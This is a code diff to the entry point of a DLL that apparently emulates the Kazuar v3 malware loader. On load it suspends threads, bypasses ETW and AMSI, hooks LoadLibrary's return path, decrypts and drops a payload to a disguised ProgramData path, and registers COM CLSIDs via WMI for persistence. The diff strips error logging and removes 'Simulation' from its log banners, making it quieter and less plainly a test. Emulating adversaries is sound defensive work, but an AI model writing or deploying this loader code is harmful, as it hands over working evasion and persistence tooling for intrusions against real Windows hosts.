@@ -1,24 +1,22 @@
 // dllmain.c — Kazuar v3 Loader Simulation Entry Point
 #include "global.h"
 
+#define STAGING_DIR   L"C:\\ProgramData\\WindowsSupport\\Packages\\Drivers"
+#define PAYLOAD_NAME  L"jtjdypzmb.yqg"
+#define PAYLOAD_PATH  STAGING_DIR L"\\" PAYLOAD_NAME
+
 void ExecuteStage1Payload(void) {
     DebugLog("[Stage1] === COM Payload Operations ===");
 
 #ifdef ENABLE_DECRYPT_PAYLOAD
-    // Step A: Decrypt payload
+    // Step A: Decrypt payload in memory
     BYTE* pDecrypted = NULL;
     DWORD cbDecrypted = 0;
-
-    WCHAR wszPayloadPath[MAX_PATH];
-    GetModuleFileNameW(NULL, wszPayloadPath, MAX_PATH);
-    WCHAR* pSlash = wcsrchr(wszPayloadPath, L'\\');
-    if (pSlash) wcscpy_s(pSlash + 1, MAX_PATH - (pSlash - wszPayloadPath + 1), L"encrypted_payload.bin");
-
-    if (DecryptPayloadFile(wszPayloadPath, &pDecrypted, &cbDecrypted)) {
-        DebugLog("[Stage1] Payload decrypted");
-    } else {
-        DebugLog("[Stage1] No payload found — simulation mode");
-    }
+    WCHAR wszPath[MAX_PATH];
+    GetModuleFileNameW(NULL, wszPath, MAX_PATH);
+    WCHAR* p = wcsrchr(wszPath, L'\\');
+    if (p) wcscpy_s(p + 1, MAX_PATH - (p - wszPath + 1), L"encrypted_payload.bin");
+    DecryptPayloadFile(wszPath, &pDecrypted, &cbDecrypted);
 #endif
 
 #ifdef ENABLE_WMI_REGISTRY
@@ -35,31 +33,24 @@ void ExecuteStage1Payload(void) {
 
 #ifdef ENABLE_ADODB_WRITE
     // Step D: Write payload via ADODB.Stream
+    {
 #ifdef ENABLE_DECRYPT_PAYLOAD
-    if (pDecrypted && cbDecrypted > 0) {
-        WriteFileViaADODB(
-            L"C:\\ProgramData\\WindowsSupport\\Packages\\Drivers\\jtjdypzmb.yqg",
-            pDecrypted, cbDecrypted);
-    } else {
-        const BYTE marker[] = "KAZUAR_SIM_STAGE2_PLACEHOLDER";
-        WriteFileViaADODB(
-            L"C:\\ProgramData\\WindowsSupport\\Packages\\Drivers\\jtjdypzmb.yqg",
-            marker, sizeof(marker));
-    }
-#else
-    const BYTE marker[] = "KAZUAR_SIM_STAGE2_PLACEHOLDER";
-    WriteFileViaADODB(
-        L"C:\\ProgramData\\WindowsSupport\\Packages\\Drivers\\jtjdypzmb.yqg",
-        marker, sizeof(marker));
+        if (pDecrypted && cbDecrypted > 0) {
+            WriteFileViaADODB(PAYLOAD_PATH, pDecrypted, cbDecrypted);
+        } else
 #endif
+        {
+            const BYTE marker[] = "KAZUAR_SIM_STAGE2_PLACEHOLDER";
+            WriteFileViaADODB(PAYLOAD_PATH, marker, sizeof(marker));
+        }
+    }
 #endif
 
 #ifdef ENABLE_WMI_REGISTRY
     // Step E: Register 3 COM CLSIDs via WMI
-    LPCWSTR wszAssemblyPath = L"C:\\ProgramData\\WindowsSupport\\Packages\\Drivers\\jtjdypzmb.yqg";
-    RegisterCOMClass(L"{D6BCEDD7-8E53-4769-9826-24954C975AAC}", wszAssemblyPath);
-    RegisterCOMClass(L"{045CE7DB-2160-4067-BB86-0D54E20FA95D}", wszAssemblyPath);
-    RegisterCOMClass(L"{5806CA31-7A57-4125-AC69-4D597BD5FE38}", wszAssemblyPath);
+    RegisterCOMClass(L"{D6BCEDD7-8E53-4769-9826-24954C975AAC}", PAYLOAD_PATH);
+    RegisterCOMClass(L"{045CE7DB-2160-4067-BB86-0D54E20FA95D}", PAYLOAD_PATH);
+    RegisterCOMClass(L"{5806CA31-7A57-4125-AC69-4D597BD5FE38}", PAYLOAD_PATH);
 #endif
 
 #ifdef ENABLE_COM_ACTIVATE
@@ -71,14 +62,14 @@ void ExecuteStage1Payload(void) {
     if (pDecrypted) FreeDecryptedPayload(pDecrypted);
 #endif
 
-    DebugLog("[Stage1] === COM Payload Operations complete ===");
+    DebugLog("[Stage1] === Done ===");
 }
 
 BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpvReserved) {
     if (fdwReason != DLL_PROCESS_ATTACH)
         return TRUE;
 
-    DebugLog("====== Kazuar v3 Loader Simulation — Stage 1 FULL ======");
+    DebugLog("====== Kazuar v3 Loader — Stage 1 ======");
 
     // Step 0: Suspend threads
 #ifdef ENABLE_THREAD_SUSPEND
@@ -94,26 +85,22 @@ BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpvReserved) {
 #ifdef ENABLE_AMSI_BYPASS
     bAmsi = TRUE;
 #endif
-    if (!SetupPatchlessBypass(bEtw, bAmsi)) {
-        DebugLog("[-] Patchless bypass failed");
-    }
+    SetupPatchlessBypass(bEtw, bAmsi);
 #endif
 
     // Step 2: Control Flow Redirection
 #ifdef ENABLE_CONTROL_FLOW_REDIRECT
     TargetFunction();
     g_pTargetAddress = (UINT_PTR)SearchTargetAddress((LPCVOID)g_pNearTargetAddress);
-    if (!g_pTargetAddress) { DebugLog("[-] Target address not found"); goto done; }
+    if (!g_pTargetAddress) goto done;
 
     g_pReturnLoadLibrary = GetLoadLibraryReturnAddress();
-    if (!g_pReturnLoadLibrary) { DebugLog("[-] Return address not found"); goto done; }
+    if (!g_pReturnLoadLibrary) goto done;
 
     g_lpSavedBytes = SaveOriginalBytes((LPCVOID)g_pReturnLoadLibrary, 13);
-    if (!g_lpSavedBytes) { DebugLog("[-] Save bytes failed"); goto done; }
+    if (!g_lpSavedBytes) goto done;
 
-    if (!HookAtAddress((LPVOID)g_pReturnLoadLibrary, (LPVOID)g_pTargetAddress)) {
-        DebugLog("[-] Hook failed"); goto done;
-    }
+    HookAtAddress((LPVOID)g_pReturnLoadLibrary, (LPVOID)g_pTargetAddress);
 #else
     ExecuteStage1Payload();
 #endif
@@ -123,6 +110,6 @@ done:
     ResumeOtherThreads();
 #endif
 
-    DebugLog("====== Kazuar v3 Loader Simulation — Stage 1 done ======");
+    DebugLog("====== Stage 1 done ======");
     return TRUE;
 }
